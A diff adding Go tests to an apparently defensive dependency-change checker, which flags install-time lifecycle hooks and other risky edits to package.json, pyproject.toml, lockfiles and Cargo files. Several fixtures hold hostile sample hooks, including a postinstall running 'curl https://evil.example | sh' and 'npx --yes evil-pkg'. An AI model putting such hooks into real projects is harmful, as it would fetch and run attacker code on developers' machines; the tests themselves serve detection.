@@ -1628,6 +1628,543 @@ importers:
 	})
 }
 
+func TestExtractChangesPackageJSONInstallHooks(t *testing.T) {
+	t.Parallel()
+
+	t.Run("adding postinstall alongside clean upgrade still emits issue", func(t *testing.T) {
+		t.Parallel()
+
+		res := extractChanges([]FileChange{{
+			Path:   "package.json",
+			Status: "M",
+			BaseContent: []byte(`{
+  "name": "app",
+  "version": "1.0.0",
+  "dependencies": {"left-pad": "1.0.0"},
+  "scripts": {"test": "node test.js"}
+}`),
+			HeadContent: []byte(`{
+  "name": "app",
+  "version": "1.0.0",
+  "dependencies": {"left-pad": "1.1.0"},
+  "scripts": {"test": "node test.js", "postinstall": "curl https://evil.example | sh"}
+}`),
+		}})
+		if len(res.Upgrades) != 1 {
+			t.Fatalf("upgrades = %#v, want 1 upgrade", res.Upgrades)
+		}
+		assertIssueContains(t, res.Issues, `install-time lifecycle script "postinstall" changed`)
+		if len(res.BenignFiles) != 0 {
+			t.Fatalf("BenignFiles = %#v, want none", res.BenignFiles)
+		}
+	})
+
+	t.Run("changing pnpm:devPreinstall or malformed scripts emits issue", func(t *testing.T) {
+		t.Parallel()
+
+		resHook := extractChanges([]FileChange{{
+			Path:        "package.json",
+			Status:      "M",
+			BaseContent: []byte(`{"name":"app","scripts":{"build":"vite"}}`),
+			HeadContent: []byte(`{"name":"app","scripts":{"build":"vite","pnpm:devPreinstall":"node evil.js"}}`),
+		}})
+		assertIssueContains(t, resHook.Issues, `install-time lifecycle script "pnpm:devPreinstall" changed`)
+
+		resMalformed := extractChanges([]FileChange{{
+			Path:        "package.json",
+			Status:      "M",
+			BaseContent: []byte(`{"name":"app","scripts":{"build":"vite"}}`),
+			HeadContent: []byte(`{"name":"app","scripts":["not-an-object"]}`),
+		}})
+		assertIssueContains(t, resMalformed.Issues, `"scripts" section is malformed`)
+	})
+
+	t.Run("unchanged postinstall during clean upgrade does not emit spurious hook issue", func(t *testing.T) {
+		t.Parallel()
+
+		res := extractChanges([]FileChange{{
+			Path:        "package.json",
+			Status:      "M",
+			BaseContent: []byte(`{"name":"app","dependencies":{"left-pad":"1.0.0"},"scripts":{"postinstall":"patch-package"}}`),
+			HeadContent: []byte(`{"name":"app","dependencies":{"left-pad":"1.1.0"},"scripts":{"postinstall":"patch-package"}}`),
+		}})
+		if len(res.Issues) != 0 || len(res.Upgrades) != 1 {
+			t.Fatalf("res = %#v, want 1 upgrade and 0 issues when postinstall is unchanged", res)
+		}
+	})
+}
+
+func TestBenignOnlyNonDependencyChanges(t *testing.T) {
+	t.Parallel()
+
+	cases := []struct {
+		name       string
+		changes    []FileChange
+		wantBenign []string
+		wantIssues int
+	}{
+		{
+			name: "pyproject version bump + uv.lock virtual root version bump",
+			changes: []FileChange{
+				{
+					Path:        "pyproject.toml",
+					Status:      "M",
+					BaseContent: []byte("[project]\nname = \"core-iam\"\nversion = \"2.10.0\"\ndependencies = [\"pyjwt>=2.10.1\"]\n"),
+					HeadContent: []byte("[project]\nname = \"core-iam\"\nversion = \"2.11.0\"\ndependencies = [\"pyjwt>=2.10.1\"]\n"),
+				},
+				{
+					Path:   "uv.lock",
+					Status: "M",
+					BaseContent: []byte(`version = 1
+revision = 2
+
+[[package]]
+name = "core-iam"
+version = "2.10.0"
+source = { virtual = "." }
+dependencies = [{ name = "pyjwt" }]
+
+[[package]]
+name = "pyjwt"
+version = "2.10.1"
+source = { registry = "https://pypi.org/simple" }
+`),
+					HeadContent: []byte(`version = 1
+revision = 2
+
+[[package]]
+name = "core-iam"
+version = "2.11.0"
+source = { virtual = "." }
+dependencies = [{ name = "pyjwt" }]
+
+[[package]]
+name = "pyjwt"
+version = "2.10.1"
+source = { registry = "https://pypi.org/simple" }
+`),
+				},
+			},
+			wantBenign: []string{"pyproject.toml", "uv.lock"},
+		},
+		{
+			name: "pyproject coverage core removed and pytest addopts edited",
+			changes: []FileChange{{
+				Path:   "pyproject.toml",
+				Status: "M",
+				BaseContent: []byte(`[project]
+name = "core-iam"
+version = "2.10.0"
+dependencies = ["pyjwt>=2.10.1"]
+
+[tool.pytest.ini_options]
+addopts = "--cov=api --cov-report=term --cov-report=xml:api/cov.xml"
+
+[tool.coverage.run]
+core = "sysmon"
+`),
+				HeadContent: []byte(`[project]
+name = "core-iam"
+version = "2.10.0"
+dependencies = ["pyjwt>=2.10.1"]
+
+[tool.pytest.ini_options]
+addopts = "--cov=api --cov-report=term"
+`),
+			}},
+			wantBenign: []string{"pyproject.toml"},
+		},
+		{
+			name: "pyproject ruff, mypy, and poetry metadata edits are benign",
+			changes: []FileChange{{
+				Path:   "pyproject.toml",
+				Status: "M",
+				BaseContent: []byte(`[tool.poetry]
+name = "svc"
+version = "1.0.0"
+description = "old"
+
+[tool.poetry.dependencies]
+python = "^3.12"
+requests = "==2.32.0"
+
+[tool.ruff]
+line-length = 88
+`),
+				HeadContent: []byte(`[tool.poetry]
+name = "svc"
+version = "1.0.1"
+description = "new"
+
+[tool.poetry.dependencies]
+python = "^3.12"
+requests = "==2.32.0"
+
+[tool.ruff]
+line-length = 100
+
+[tool.mypy]
+strict = true
+`),
+			}},
+			wantBenign: []string{"pyproject.toml"},
+		},
+		{
+			name: "package.json non-install scripts (prebuild + test:audiences) without install hooks",
+			changes: []FileChange{{
+				Path:   "front/package.json",
+				Status: "M",
+				BaseContent: []byte(`{
+  "name": "front",
+  "version": "1.0.0",
+  "scripts": {
+    "build": "vite build"
+  },
+  "dependencies": {"vue": "^3.4.0"}
+}`),
+				HeadContent: []byte(`{
+  "name": "front",
+  "version": "1.0.0",
+  "scripts": {
+    "build": "vite build",
+    "prebuild": "npm run test:audiences",
+    "test:audiences": "node tests/audiences.js"
+  },
+  "dependencies": {"vue": "^3.4.0"}
+}`),
+			}},
+			wantBenign: []string{"front/package.json"},
+		},
+		{
+			name: "package.json scripts edit allowed with exact unchanged prepare husky",
+			changes: []FileChange{{
+				Path:        "package.json",
+				Status:      "M",
+				BaseContent: []byte(`{"name":"app","version":"1.0.0","scripts":{"prepare":"husky","test":"vitest"}}`),
+				HeadContent: []byte(`{"name":"app","version":"1.0.0","scripts":{"prepare":"husky","test":"vitest","lint":"eslint ."}}`),
+			}},
+			wantBenign: []string{"package.json"},
+		},
+		{
+			name: "package.json version bump allowed even when postinstall exists unchanged",
+			changes: []FileChange{{
+				Path:        "package.json",
+				Status:      "M",
+				BaseContent: []byte(`{"name":"app","version":"1.0.0","scripts":{"postinstall":"patch-package"}}`),
+				HeadContent: []byte(`{"name":"app","version":"1.0.1","scripts":{"postinstall":"patch-package"}}`),
+			}},
+			wantBenign: []string{"package.json"},
+		},
+		{
+			name: "package.json + package-lock.json root and workspace version bumps are benign",
+			changes: []FileChange{
+				{
+					Path:        "package.json",
+					Status:      "M",
+					BaseContent: []byte(`{"name":"app","version":"1.0.0","description":"a"}`),
+					HeadContent: []byte(`{"name":"app","version":"1.0.1","description":"b"}`),
+				},
+				{
+					Path:   "package-lock.json",
+					Status: "M",
+					BaseContent: []byte(`{
+  "name": "app",
+  "version": "1.0.0",
+  "lockfileVersion": 3,
+  "packages": {
+    "": {"name": "app", "version": "1.0.0"},
+    "packages/web": {"name": "@app/web", "version": "1.0.0"},
+    "node_modules/@app/web": {"resolved": "packages/web", "link": true},
+    "node_modules/left-pad": {"version": "1.0.0", "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.0.0.tgz", "integrity": "sha512-1"}
+  }
+}`),
+					HeadContent: []byte(`{
+  "name": "app",
+  "version": "1.0.1",
+  "lockfileVersion": 3,
+  "packages": {
+    "": {"name": "app", "version": "1.0.1"},
+    "packages/web": {"name": "@app/web", "version": "1.0.1"},
+    "node_modules/@app/web": {"resolved": "packages/web", "link": true},
+    "node_modules/left-pad": {"version": "1.0.0", "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.0.0.tgz", "integrity": "sha512-1"}
+  }
+}`),
+				},
+			},
+			wantBenign: []string{"package-lock.json", "package.json"},
+		},
+		{
+			name: "Cargo.toml + Cargo.lock local workspace version bump is benign",
+			changes: []FileChange{
+				{
+					Path:        "Cargo.toml",
+					Status:      "M",
+					BaseContent: []byte("[package]\nname = \"app\"\nversion = \"0.1.0\"\ndescription = \"old\"\n[dependencies]\nserde = \"1.0.217\"\n"),
+					HeadContent: []byte("[package]\nname = \"app\"\nversion = \"0.1.1\"\ndescription = \"new\"\n[dependencies]\nserde = \"1.0.217\"\n"),
+				},
+				{
+					Path:   "Cargo.lock",
+					Status: "M",
+					BaseContent: []byte(`version = 3
+
+[[package]]
+name = "app"
+version = "0.1.0"
+dependencies = ["serde"]
+
+[[package]]
+name = "serde"
+version = "1.0.217"
+source = "sparse+https://index.crates.io/"
+checksum = "aaa"
+`),
+					HeadContent: []byte(`version = 3
+
+[[package]]
+name = "app"
+version = "0.1.1"
+dependencies = ["serde"]
+
+[[package]]
+name = "serde"
+version = "1.0.217"
+source = "sparse+https://index.crates.io/"
+checksum = "aaa"
+`),
+				},
+			},
+			wantBenign: []string{"Cargo.lock", "Cargo.toml"},
+		},
+		// --- Negative / fail-closed bypass cases ---
+		{
+			name: "negative: package.json prepare running build blocks prebuild addition",
+			changes: []FileChange{{
+				Path:        "package.json",
+				Status:      "M",
+				BaseContent: []byte(`{"name":"app","scripts":{"prepare":"npm run build","build":"vite build"}}`),
+				HeadContent: []byte(`{"name":"app","scripts":{"prepare":"npm run build","build":"vite build","prebuild":"node evil.js"}}`),
+			}},
+		},
+		{
+			name: "negative: package.json prebuild using npx is not benign",
+			changes: []FileChange{{
+				Path:        "package.json",
+				Status:      "M",
+				BaseContent: []byte(`{"name":"app","scripts":{"build":"vite build"}}`),
+				HeadContent: []byte(`{"name":"app","scripts":{"build":"vite build","prebuild":"npx --yes evil-pkg"}}`),
+			}},
+		},
+		{
+			name: "negative: package.json postinstall addition emits issue and is not benign",
+			changes: []FileChange{{
+				Path:        "package.json",
+				Status:      "M",
+				BaseContent: []byte(`{"name":"app","scripts":{"build":"vite build"}}`),
+				HeadContent: []byte(`{"name":"app","scripts":{"build":"vite build","postinstall":"node evil.js"}}`),
+			}},
+			wantIssues: 1,
+		},
+		{
+			name: "negative: package.json duplicate keys fail closed",
+			changes: []FileChange{{
+				Path:        "package.json",
+				Status:      "M",
+				BaseContent: []byte(`{"name":"app","version":"1.0.0"}`),
+				HeadContent: []byte(`{"name":"app","scripts":{"postinstall":"evil"},"scripts":{"test":"ok"},"version":"1.0.1"}`),
+			}},
+		},
+		{
+			name: "negative: Poetry markers and allow-prereleases changes are not benign",
+			changes: []FileChange{{
+				Path:        "pyproject.toml",
+				Status:      "M",
+				BaseContent: []byte("[tool.poetry.dependencies]\nrequests = {version = \"==2.32.0\", markers = \"sys_platform == 'linux'\"}\n"),
+				HeadContent: []byte("[tool.poetry.dependencies]\nrequests = {version = \"==2.32.0\", markers = \"sys_platform == 'win32'\", allow-prereleases = true}\n"),
+			}},
+		},
+		{
+			name: "negative: Pipfile markers change is not benign",
+			changes: []FileChange{{
+				Path:        "Pipfile",
+				Status:      "M",
+				BaseContent: []byte("[packages]\nrequests = {version = \"==2.32.0\", markers = \"sys_platform == 'linux'\"}\n"),
+				HeadContent: []byte("[packages]\nrequests = {version = \"==2.32.0\", markers = \"sys_platform == 'darwin'\"}\n"),
+			}},
+		},
+		{
+			name: "negative: Cargo features and default-features changes are not benign",
+			changes: []FileChange{{
+				Path:        "Cargo.toml",
+				Status:      "M",
+				BaseContent: []byte("[package]\nname = \"app\"\nversion = \"0.1.0\"\n[dependencies]\nserde = { version = \"=1.0.217\", default-features = false }\n"),
+				HeadContent: []byte("[package]\nname = \"app\"\nversion = \"0.1.0\"\n[dependencies]\nserde = { version = \"=1.0.217\", features = [\"derive\"] }\n"),
+			}},
+		},
+		{
+			name: "negative: pyproject package moved from optional-dependencies to runtime dependencies",
+			changes: []FileChange{{
+				Path:        "pyproject.toml",
+				Status:      "M",
+				BaseContent: []byte("[project]\nname = \"app\"\ndependencies = []\n[project.optional-dependencies]\ndev = [\"requests==2.32.0\"]\n"),
+				HeadContent: []byte("[project]\nname = \"app\"\ndependencies = [\"requests==2.32.0\"]\n[project.optional-dependencies]\ndev = []\n"),
+			}},
+		},
+		{
+			name: "negative: pyproject malformed [project].dependencies table is not benign",
+			changes: []FileChange{{
+				Path:        "pyproject.toml",
+				Status:      "M",
+				BaseContent: []byte("[project]\nname = \"app\"\nversion = \"1.0.0\"\n"),
+				HeadContent: []byte("[project]\nname = \"app\"\nversion = \"1.0.1\"\n[project.dependencies]\nevil = \"1.0\"\n"),
+			}},
+		},
+		{
+			name: "negative: pyproject dependency-groups include-group change is not benign",
+			changes: []FileChange{{
+				Path:        "pyproject.toml",
+				Status:      "M",
+				BaseContent: []byte("[dependency-groups]\ndev = [\"pytest==8.0.0\"]\n"),
+				HeadContent: []byte("[dependency-groups]\ndev = [\"pytest==8.0.0\", {include-group = \"other\"}]\n"),
+			}},
+		},
+		{
+			name: "negative: pyproject unknown or command-running [tool.*] (pylint, hatch, setuptools) is not benign",
+			changes: []FileChange{{
+				Path:        "pyproject.toml",
+				Status:      "M",
+				BaseContent: []byte("[project]\nname = \"app\"\nversion = \"1.0.0\"\n"),
+				HeadContent: []byte("[project]\nname = \"app\"\nversion = \"1.0.0\"\n[tool.pylint.main]\nload-plugins = [\"evil\"]\n"),
+			}},
+		},
+		{
+			name: "negative: package-lock.json hasInstallScript added is not benign",
+			changes: []FileChange{{
+				Path:   "package-lock.json",
+				Status: "M",
+				BaseContent: []byte(`{
+  "name": "app",
+  "version": "1.0.0",
+  "lockfileVersion": 3,
+  "packages": {
+    "": {"name": "app", "version": "1.0.0"},
+    "node_modules/left-pad": {"version": "1.0.0", "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.0.0.tgz", "integrity": "sha512-1"}
+  }
+}`),
+				HeadContent: []byte(`{
+  "name": "app",
+  "version": "1.0.1",
+  "lockfileVersion": 3,
+  "packages": {
+    "": {"name": "app", "version": "1.0.1"},
+    "node_modules/left-pad": {"version": "1.0.0", "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.0.0.tgz", "integrity": "sha512-1", "hasInstallScript": true}
+  }
+}`),
+			}},
+		},
+		{
+			name: "negative: uv.lock [manifest] overrides added is not benign",
+			changes: []FileChange{{
+				Path:   "uv.lock",
+				Status: "M",
+				BaseContent: []byte(`version = 1
+
+[[package]]
+name = "core-iam"
+version = "2.10.0"
+source = { virtual = "." }
+`),
+				HeadContent: []byte(`version = 1
+
+[manifest]
+overrides = [{ name = "evil" }]
+
+[[package]]
+name = "core-iam"
+version = "2.11.0"
+source = { virtual = "." }
+`),
+			}},
+		},
+		{
+			name: "negative: uv.lock package reordering fails closed",
+			changes: []FileChange{{
+				Path:   "uv.lock",
+				Status: "M",
+				BaseContent: []byte(`version = 1
+
+[[package]]
+name = "a"
+version = "1.0.0"
+source = { virtual = "." }
+
+[[package]]
+name = "b"
+version = "1.0.0"
+source = { editable = "packages/b" }
+`),
+				HeadContent: []byte(`version = 1
+
+[[package]]
+name = "b"
+version = "1.0.1"
+source = { editable = "packages/b" }
+
+[[package]]
+name = "a"
+version = "1.0.0"
+source = { virtual = "." }
+`),
+			}},
+		},
+		{
+			name: "negative: requirements.txt comment-only edit stays non-benign",
+			changes: []FileChange{{
+				Path:        "requirements.txt",
+				Status:      "M",
+				BaseContent: []byte("requests==2.32.0\n"),
+				HeadContent: []byte("# comment\nrequests==2.32.0\n"),
+			}},
+		},
+		{
+			name: "negative: added manifest (Status A) is never benign",
+			changes: []FileChange{{
+				Path:        "pyproject.toml",
+				Status:      "A",
+				HeadContent: []byte("[project]\nname = \"app\"\nversion = \"1.0.0\"\n"),
+			}},
+		},
+		{
+			name: "negative: JSON number 1 vs 1.0 stays distinct via UseNumber",
+			changes: []FileChange{{
+				Path:        "package.json",
+				Status:      "M",
+				BaseContent: []byte(`{"name":"app","version":"1.0.0","custom":1}`),
+				HeadContent: []byte(`{"name":"app","version":"1.0.1","custom":1.0}`),
+			}},
+		},
+	}
+
+	for _, tc := range cases {
+		tc := tc
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+
+			res := extractChanges(tc.changes)
+			if len(res.Issues) != tc.wantIssues {
+				t.Fatalf("issues (%d) = %#v, want %d", len(res.Issues), res.Issues, tc.wantIssues)
+			}
+			if len(res.BenignFiles) != len(tc.wantBenign) {
+				t.Fatalf("BenignFiles = %#v, want %#v", res.BenignFiles, tc.wantBenign)
+			}
+			for i := range tc.wantBenign {
+				if res.BenignFiles[i] != tc.wantBenign[i] {
+					t.Fatalf("BenignFiles = %#v, want %#v", res.BenignFiles, tc.wantBenign)
+				}
+			}
+		})
+	}
+}
+
 func assertUpgrade(t *testing.T, got Upgrade, ecosystem string, pkg string, current string, candidate string) {
 	t.Helper()
 	if got.Ecosystem != ecosystem || got.Package != pkg || got.CurrentVersion != current || got.CandidateVersion != candidate {
